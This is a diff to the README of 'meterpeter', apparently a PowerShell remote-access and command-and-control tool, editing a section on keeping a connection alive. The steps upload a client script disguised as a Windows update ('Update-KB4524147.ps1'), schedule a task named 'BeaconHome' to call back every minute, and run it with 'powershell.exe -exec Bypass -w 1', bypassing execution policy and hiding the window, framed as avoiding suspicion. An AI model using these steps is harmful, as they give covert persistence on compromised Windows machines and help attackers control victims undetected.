@@ -73,15 +73,16 @@ on your machines without looking suspicious, that's the reason why we tend to co
 ### meterpeter - Migrate from Client.exe to a stable connection<br />
 
   - **Description:** ...<br />
+    - **Remark:** **[`Schtasks.exe`](https://docs.microsoft.com/en-us/windows/win32/taskschd/schtasks)** in some systems its configurated to **NOT** run tasks under baterie usage.
 
-1º - **`:meterpeter> upload`**<= upload Client.ps1 to TMP folder<br />
+1º - **`:meterpeter> upload`**<= Use meterpeter upload function.<br />
 2º - **` - Upload Local File: Update-KB4524147.ps1`**<= upload Client.ps1 to TMP folder<br /><br />
 
 
-3º - **`:meterpeter:Adv:Task> create`**<= Create a new task<br />
-4º - **` - Input TaskName to create: BeaconHome`** <= TaskName to Create<br />
-5º - **` - Input Interval (in minuts): 1`** <= beacon Home with 1 minute of interval<br />
-6º - **` - Task Duration (from 1 TO 9 Hours): 1`** <= Task duration (it does not work on baterie)<br />
+3º - **`:meterpeter:Adv:Task> create`**<= Create a new remote task.<br />
+4º - **` - Input TaskName to create: BeaconHome`** <= TaskName to be Created.<br />
+5º - **` - Input Interval (in minuts): 1`** <= beacon Home with 1 minute of interval.<br />
+6º - **` - Task Duration (from 1 TO 9 Hours): 1`** <= Remote Task duration.<br />
 7º - **` - Input Command|Binary Path: powershell.exe -exec Bypass -w 1 -File C:\Users\pedro\AppData\Local\Temp\Update-KB4524147.ps1`**<br /><br />
 
 
